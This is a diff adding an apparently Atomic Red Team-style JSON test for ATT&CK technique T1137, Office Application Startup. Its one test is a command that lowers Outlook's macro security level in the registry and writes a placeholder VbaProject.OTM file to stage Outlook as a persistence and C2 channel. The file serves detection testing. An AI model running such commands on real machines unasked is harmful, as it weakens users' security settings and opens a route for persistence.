@@ -1,0 +1,13 @@
+{
+  "ID": "T1137",
+  "Title": "Office Application Startup",
+  "Description": "Adversaries abuse Microsoft Office application startup mechanisms, such as macros and templates, to establish persistence and execute arbitrary commands whenever an Office application is launched.",
+  "atomic_tests": [
+    {
+      "title": "Office Application Startup - Outlook as a C2",
+      "auto_generated_guid": "bfe6ac15-c50b-4c4f-a186-0fc6b8ba936c",
+      "description": "Enables Outlook macro execution via registry and creates a VbaProject.OTM file to use Outlook as a persistence/C2 mechanism.",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\16.0\\Outlook\\Security\" /v Level /t REG_DWORD /d 1 /f\nmkdir  %APPDATA%\\Microsoft\\Outlook\\ >nul 2>&1\necho \"Atomic Red Team TEST\" > %APPDATA%\\Microsoft\\Outlook\\VbaProject.OTM\n"
+    }
+  ]
+}
